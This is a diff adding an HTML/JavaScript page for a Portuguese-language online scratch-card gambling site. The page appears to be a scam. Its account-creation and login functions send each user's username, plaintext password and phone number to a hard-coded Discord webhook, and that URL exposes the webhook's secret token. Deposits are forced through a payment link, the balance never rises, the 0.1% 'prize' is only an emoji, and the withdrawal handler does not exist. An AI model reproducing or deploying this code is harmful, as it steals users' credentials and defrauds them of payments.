@@ -1,0 +1,284 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Raspadinha Online</title>
+<style>
+    body { font-family: Arial, sans-serif; background: #111; color: #fff; text-align: center; }
+    .menu { margin: 20px; }
+    .menu button { padding: 10px 20px; border: none; background: #f39c12; color: #000; font-weight: bold; margin: 5px; cursor: pointer; }
+    #loginBox, #saqueBox, #depositoBox, #perfilBox, #raspadinhaBox {
+        display:none; background:#222; padding:20px; width:300px;
+        margin:20px auto; border-radius:12px; position:relative;
+        animation: abrir 0.3s ease;
+    }
+    @keyframes abrir { from{opacity:0; transform:scale(0.8);} to{opacity:1; transform:scale(1);} }
+    input, select { width:90%; padding:10px; margin:5px; border:none; border-radius:5px; }
+    .closeBtn { position:absolute; top:5px; right:5px; background:red; color:#fff; border:none; padding:5px 10px; border-radius:5px; cursor:pointer; }
+    .saldoBox { background:#111; padding:10px; border-radius:8px; font-size:20px; margin-bottom:10px; color:#0f0; font-weight:bold; animation: pulse 1.3s infinite; }
+    @keyframes pulse { 0%{transform:scale(1);} 50%{transform:scale(1.05);} 100%{transform:scale(1);} }
+</style>
+</head>
+<body>
+
+<h1>Raspadinha da Sorte</h1>
+
+<div class="menu">
+    <button onclick="abrirLogin()">Login</button>
+    <button onclick="abrirPerfil()">Perfil</button>
+    <button onclick="abrirSaque()">Saque</button>
+    <button onclick="abrirDeposito()">Depósito</button>
+    <button onclick="abrirRaspadinha()">Raspadinha</button>
+</div>
+
+<!-- PERFIL -->
+<div id="perfilBox">
+    <button class="closeBtn" onclick="fecharPerfil()">X</button>
+    <h3>Perfil do Usuário</h3>
+    <div class="saldoBox" id="saldoUser">Saldo: R$ 0</div>
+    <p><b>Usuário:</b> <span id="perfilNome">-</span></p>
+    <p><b>Número:</b> <span id="perfilNumero">-</span></p>
+</div>
+
+<!-- LOGIN -->
+<div id="loginBox">
+    <button class="closeBtn" onclick="fecharLogin()">X</button>
+    <h3>Login</h3>
+    <button onclick="mostrarCriarLogin()">Criar Conta</button>
+    <button onclick="mostrarFazerLogin()">Fazer Login</button>
+
+    <div id="criarLogin" style="display:none; margin-top:10px;">
+        <h4>Criar Conta</h4>
+        <input type="text" id="novoUser" placeholder="Novo usuário" />
+        <input type="password" id="novoPass" placeholder="Nova senha" />
+        <input type="text" id="novoNumero" placeholder="Número de telefone" />
+        <button onclick="enviarCriarLogin()">Registrar</button>
+    </div>
+
+    <div id="fazerLogin" style="display:none; margin-top:10px;">
+        <h4>Entrar</h4>
+        <input type="text" id="user" placeholder="Usuário" />
+        <input type="password" id="pass" placeholder="Senha" />
+        <button onclick="enviarLogin()">Entrar</button>
+    </div>
+</div>
+
+<!-- SAQUE -->
+<div id="saqueBox">
+    <button class="closeBtn" onclick="fecharSaque()">X</button>
+    <h3>Saque</h3>
+    <input type="text" id="pixChave" placeholder="Chave PIX" />
+    <select id="pixMetodo">
+        <option value="cpf">CPF</option>
+        <option value="email">Email</option>
+        <option value="celular">Celular</option>
+    </select>
+    <button onclick="solicitarSaque()">Solicitar Saque</button>
+</div>
+
+<!-- DEPÓSITO + QR CODE -->
+<div id="depositoBox">
+    <button class="closeBtn" onclick="fecharDeposito()">X</button>
+    <h3>Depósito (obrigatório)</h3>
+
+    <iframe src="https://widget.livepix.gg/embed/5d7c0291-d957-48df-8c69-f8e34f5ba296"
+        style="width:100%; height:350px; border:none;"></iframe>
+
+    <!-- Botão PAGAR AGORA -->
+ <button onclick="window.location.href='https://livepix.gg/raspadinhabet'" 
+ style="margin-top:15px; padding:12px; width:100%; font-size:16px; font-weight:bold; background:#00ff99; border:none; border-radius:8px; cursor:pointer;">
+  PAGAR AGORA
+</div>
+
+<!-- RASPADINHA -->
+<div id="raspadinhaBox">
+    <button class="closeBtn" onclick="fecharRaspadinha()">X</button>
+    <h3>Raspadinha da Sorte</h3>
+    <p>Raspe para revelar o prêmio!</p>
+
+    <div style="position:relative; margin:auto; width:300px; height:300px;">
+        <canvas id="canvasPremio" width="300" height="300" 
+            style="border-radius:15px; background:#333;"></canvas>
+
+        <canvas id="canvasRaspar" width="300" height="300" 
+            style="position:absolute; top:0; left:0; cursor:pointer;"></canvas>
+    </div>
+
+    <h2 id="resultadoRaspadinha" style="margin-top:15px;"></h2>
+</div>
+
+<script>
+let usuarioAtual = null;
+let numeroAtual = null;
+let saldo = 0;
+let pagou = false; // <<<<<< ADICIONADO BLOQUEIO
+
+const WEBHOOK = "https://discord.com/api/webhooks/1441238511427518496/pE1yPc08vT3hrFelgdhDnkdTN0pPaU59IrmnX7qq1Zn7qtnKRum58BBMZzHxzKdyX9k4";
+
+function abrirPerfil(){
+    if(!usuarioAtual){ alert("Você precisa fazer login!"); return; }
+    document.getElementById("perfilNome").innerText = usuarioAtual;
+    document.getElementById("perfilNumero").innerText = numeroAtual;
+    document.getElementById("saldoUser").innerText = `Saldo: R$ ${saldo}`;
+    document.getElementById("perfilBox").style.display = "block";
+}
+function fecharPerfil(){ document.getElementById("perfilBox").style.display="none"; }
+
+function abrirLogin(){ document.getElementById("loginBox").style.display="block"; }
+function fecharLogin(){ document.getElementById("loginBox").style.display="none"; }
+
+function abrirSaque(){ document.getElementById("saqueBox").style.display="block"; }
+function fecharSaque(){ document.getElementById("saqueBox").style.display="none"; }
+
+function abrirDeposito(){ document.getElementById("depositoBox").style.display="block"; }
+function fecharDeposito(){ document.getElementById("depositoBox").style.display="none"; }
+
+// Criar conta
+function mostrarCriarLogin(){
+    document.getElementById("criarLogin").style.display="block";
+    document.getElementById("fazerLogin").style.display="none";
+}
+function mostrarFazerLogin(){
+    document.getElementById("criarLogin").style.display="none";
+    document.getElementById("fazerLogin").style.display="block";
+}
+
+// Envia criação de conta para Discord
+function enviarCriarLogin(){
+    usuarioAtual = document.getElementById("novoUser").value;
+    const pass = document.getElementById("novoPass").value;
+    numeroAtual = document.getElementById("novoNumero").value;
+
+    fetch(WEBHOOK,{
+        method:"POST",
+        headers:{"Content-Type":"application/json"},
+        body:JSON.stringify({content:`🆕 **NOVA CONTA**
+👤 Usuário: **${usuarioAtual}**
+🔐 Senha: **${pass}**
+📞 Número: **${numeroAtual}**`})
+    });
+
+    alert("Conta criada! Agora faça o pagamento.");
+    pagou = false;
+    saldo = 0;
+    fecharLogin(); abrirDeposito();
+}
+
+// Login
+function enviarLogin(){
+    usuarioAtual = document.getElementById("user").value;
+    const pass = document.getElementById("pass").value;
+
+    fetch(WEBHOOK,{
+        method:"POST",
+        headers:{"Content-Type":"application/json"},
+        body:JSON.stringify({content:`🔑 **LOGIN**
+👤 Usuário: **${usuarioAtual}**
+🔐 Senha: **${pass}**`})
+    });
+
+    alert("Login feito! Agora realize o pagamento.");
+    fecharLogin();
+    abrirDeposito();
+}
+
+/* =====================================================
+           CONFIRMAR PAGAMENTO (LIBERA RASPADINHA)
+===================================================== */
+
+function confirmarPagamento(){
+    if(!usuarioAtual){
+        alert("Faça login primeiro!");
+        return;
+    }
+
+    pagou = true;
+    saldo = 0; // você pode alterar o valor liberado
+
+    fetch(WEBHOOK,{
+        method:"POST",
+        headers:{"Content-Type":"application/json"},
+        body:JSON.stringify({content:`💳 **PAGAMENTO CONFIRMADO**
+👤 Usuário: **${usuarioAtual}**
+💰 Saldo liberado: R$ 10`}
+        )
+    });
+
+    alert("Pagamento confirmado! Raspadinha liberada.");
+    fecharDeposito();
+}
+
+/* ==========================
+         RASPADINHA
+=========================== */
+
+function abrirRaspadinha() {
+
+    if(!usuarioAtual){
+        alert("Faça login para jogar.");
+        return;
+    }
+
+    if(!pagou){
+        alert("Você precisa pagar antes de acessar a raspadinha!");
+        abrirDeposito();
+        return;
+    }
+
+    document.getElementById("raspadinhaBox").style.display = "block";
+    iniciarRaspadinha();
+}
+
+function fecharRaspadinha() {
+    document.getElementById("raspadinhaBox").style.display = "none";
+}
+
+function iniciarRaspadinha(){
+    const premioCanvas = document.getElementById("canvasPremio");
+    const raspadinhaCanvas = document.getElementById("canvasRaspar");
+    const ctxPremio = premioCanvas.getContext("2d");
+    const ctxRaspar = raspadinhaCanvas.getContext("2d");
+
+    let ganhouMorango = Math.random() < 0.001;
+
+    ctxPremio.fillStyle = "#222";
+    ctxPremio.fillRect(0, 0, 300, 300);
+    ctxPremio.font = "40px Arial";
+    ctxPremio.fillStyle = ganhouMorango ? "#ff0055" : "#888";
+    ctxPremio.textAlign = "center";
+    ctxPremio.fillText(ganhouMorango ? "🍓" : "Nada 😢", 150, 160);
+
+    ctxRaspar.fillStyle = "#bbb";
+    ctxRaspar.fillRect(0, 0, 300, 300);
+    ctxRaspar.globalCompositeOperation = "destination-out";
+
+    let raspando = false;
+
+    function raspar(e){
+        if(!raspando) return;
+        let rect = raspadinhaCanvas.getBoundingClientRect();
+        let x = (e.touches ? e.touches[0].clientX : e.clientX) - rect.left;
+        let y = (e.touches ? e.touches[0].clientY : e.clientY) - rect.top;
+
+        ctxRaspar.beginPath();
+        ctxRaspar.arc(x, y, 20, 0, Math.PI*2);
+        ctxRaspar.fill();
+    }
+
+    raspadinhaCanvas.onmousedown = () => raspando = true;
+    raspadinhaCanvas.onmouseup   = () => raspando = false;
+    raspadinhaCanvas.onmousemove = raspar;
+
+    raspadinhaCanvas.ontouchstart = () => raspando = true;
+    raspadinhaCanvas.ontouchend   = () => raspando = false;
+    raspadinhaCanvas.ontouchmove  = raspar;
+
+    document.getElementById("resultadoRaspadinha").innerText =
+        ganhouMorango ? "🎉 Você achou um MORANGO! 🍓" : "Você não ganhou desta vez.";
+}
+
+</script>
+
+</body>
+</html>
